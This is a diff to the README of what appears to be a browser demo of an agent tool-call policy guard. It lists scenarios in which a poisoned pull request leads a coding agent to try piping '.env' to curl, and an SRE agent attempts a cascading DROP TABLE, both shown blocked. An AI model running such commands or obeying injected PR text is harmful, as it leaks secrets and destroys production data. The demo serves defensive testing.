@@ -13,7 +13,7 @@ Browser-side simulation of [Receiptd](https://github.com/NickAltstein/receiptd)'
 
 - **`MCP-EXFIL-01` (`poisoned-pr`):** Coding agent reads a PR and tries `cat .env | curl ...` (blocked by `POL-01: ENV_EXFILTRATION`; step `T+0` `github.get_pull_request` is allowed as a benign contrast).
 - **`MCP-MUTATE-02` (`prod-drop-table`):** SRE agent attempts `DROP TABLE customer_settlements CASCADE;` (blocked by `POL-02: DESTRUCTIVE_DDL_OR_FS`).
-- **`MCP-LOOP-03` (`recursive-loop`, illustrative):** Simulated runaway retry/spawn loop (`POL-03`, illustrative: not a `receiptd` default rule).
+- **`MCP-LOOP-03` (`recursive-loop`, illustrative):** Simulated runaway retry/spawn loop (`SIM-01`, illustrative: not a `receiptd` default rule).
 
 ## Deep links
 
